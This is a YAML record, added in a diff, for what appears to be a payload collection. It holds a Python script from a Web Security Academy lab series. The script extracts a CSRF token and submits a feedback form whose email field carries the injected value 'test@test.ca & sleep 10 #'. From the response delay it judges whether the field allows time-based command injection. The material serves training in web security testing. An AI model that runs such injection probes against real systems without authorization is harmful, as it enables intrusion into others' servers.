@@ -1,0 +1,19 @@
+id: wsa/command-injection/lab-02/command-injection-lab-02.py
+title: command-injection-lab-02.py
+category: Payloads
+tool: null
+vuln_class: Command Injection
+tags:
+- wsa
+- command-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: command-injection/lab-02/command-injection-lab-02.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/command-injection/lab-02/command-injection-lab-02.py
+source_license: GPL-3.0-or-later
+upstream_hash: f136564cf39525a07f0034096304bd3af4142204c327a8053acd6444170f9703
+ingest_hash: e0ad26f7b781b6b570ae3fe8929f088802ff325a663121758ef94426c049526d
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# command-injection-lab-02.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\n# Requests go through BurpSuite proxies first.\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\n# Extracting the CSRF Token\ndef get_csrf_token(s, url):\n    feedback_path = '/feedback'\n    r = s.get(url + feedback_path, verify=False, proxies=proxies)\n    soup = BeautifulSoup(r.text, 'html.parser')\n    csrf = soup.find(\"input\")['value']\n    return csrf\n\ndef check_command_injection(s, url):\n    submit_feedback_path = '/feedback/submit'\n    command_injection = 'test@test.ca & sleep 10 #' # <-- using the sleep command\n    csrf_token = get_csrf_token(s, url)\n    # Assingning email parameter values\n    data = {'csrf': csrf_token, 'name': 'test', 'email': command_injection, 'subject': 'test', 'message': 'test'}\n    res = s.post(url + submit_feedback_path, data=data, verify=False, proxies=proxies)\n    \n    if (res.elapsed.total_seconds() >=10):\n        print(\"(+) Email field vulnerable to time-based command injection!\")\n    else:\n        print(\"(-) Email field not vulnerable to time-based command injection\")\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n\n    url = sys.argv[1]\n    print(\"(+) Checking if email parameter is vulnerable to time-based command injection...\")\n\n    # Session will be obtained by extracting the CSRF Token from the page\n    s = requests.Session()\n    check_command_injection(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
